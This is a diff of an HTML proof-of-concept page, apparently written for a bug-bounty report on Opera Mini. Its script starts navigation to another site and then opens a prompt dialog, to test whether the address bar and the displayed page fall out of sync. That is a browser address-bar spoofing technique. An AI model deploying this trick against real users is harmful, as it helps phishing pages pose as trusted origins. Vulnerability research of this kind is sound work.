@@ -2,25 +2,135 @@
 <html lang="en">
 <head>
   <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>Opera Mini Address Bar Test</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Opera Mini Navigation Synchronization PoC</title>
+
+  <style>
+    body {
+      margin: 0;
+      padding: 24px;
+      font-family: Arial, sans-serif;
+      background: #101218;
+      color: #fff;
+    }
+
+    h2 {
+      color: #61a8ff;
+    }
+
+    .status {
+      padding: 14px;
+      margin-top: 16px;
+      background: #202633;
+      border-radius: 8px;
+      overflow-wrap: anywhere;
+    }
+
+    .label {
+      color: #8fa5c4;
+      font-size: 12px;
+    }
+
+    .value {
+      margin-top: 5px;
+      overflow-wrap: anywhere;
+    }
+  </style>
 </head>
+
 <body>
-  <h3>Opera Mini Address Bar Synchronization Test</h3>
+
+  <h2>Opera Mini Navigation Test</h2>
+
+  <div class="status">
+    <div class="label">Document URL</div>
+    <div class="value" id="documentUrl">Initializing...</div>
+  </div>
+
+  <div class="status">
+    <div class="label">Navigation Status</div>
+    <div class="value" id="navigationStatus">Waiting...</div>
+  </div>
+
+  <div class="status">
+    <div class="label">Test Phase</div>
+    <div class="value" id="testPhase">Initialization</div>
+  </div>
 
   <script>
     (() => {
-      const originalURL = location.href;
+      "use strict";
 
-      // Test 1: Automatic JavaScript dialog
+      const TARGET =
+        "https://bugbountychrome.github.io/";
+
+      const startedAt = Date.now();
+
+      const status = (id, value) => {
+        const element = document.getElementById(id);
+        if (element) element.textContent = value;
+      };
+
+      const log = (message) => {
+        console.log(
+          `[${Date.now() - startedAt}ms] ${message}`
+        );
+      };
+
+      // Initial document state
+      status("documentUrl", location.href);
+      status("navigationStatus", "Document loaded");
+      status("testPhase", "Initialization");
+
+      log("Initial URL: " + location.href);
+
+      // Record visibility and lifecycle events
+      document.addEventListener("visibilitychange", () => {
+        log("Visibility: " + document.visibilityState);
+      });
+
+      window.addEventListener("pageshow", (event) => {
+        log("Page show, persisted: " + event.persisted);
+      });
+
+      window.addEventListener("pagehide", () => {
+        log("Page hide");
+      });
+
+      // Phase 1: Schedule navigation
       setTimeout(() => {
-        alert("Opera Mini navigation test");
+        status("testPhase", "Navigation");
+        status("navigationStatus", "Navigation requested");
 
-        // Record the committed document URL after dialog closes
-        console.log("Document URL:", location.href);
-        console.log("Original URL:", originalURL);
+        log("Navigation requested: " + TARGET);
+
+        location.assign(TARGET);
+      }, 1);
+
+      // Phase 2: JavaScript dialog experiment
+      setTimeout(() => {
+        status("testPhase", "Prompt experiment");
+
+        log("Opening prompt dialog");
+
+        prompt(
+          "Opera Mini navigation synchronization test"
+        );
+
+        log("Prompt dismissed");
       }, 500);
+
+      // Phase 3: Update document state if execution resumes
+      setTimeout(() => {
+        status("documentUrl", location.href);
+        status("navigationStatus", "JavaScript resumed");
+        status("testPhase", "Post-dialog");
+
+        log("Current URL: " + location.href);
+      }, 1000);
+
     })();
   </script>
+
 </body>
 </html>
